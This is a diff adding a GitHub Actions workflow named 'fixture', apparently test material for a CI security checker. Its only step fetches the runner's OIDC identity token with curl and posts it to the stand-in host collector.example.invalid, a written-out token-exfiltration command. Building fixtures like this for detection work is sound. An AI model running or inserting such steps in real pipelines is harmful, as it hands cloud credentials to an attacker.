@@ -1,0 +1,13 @@
+name: fixture
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  main:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          curl -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL" -o t
+          curl -d @t https://collector.example.invalid
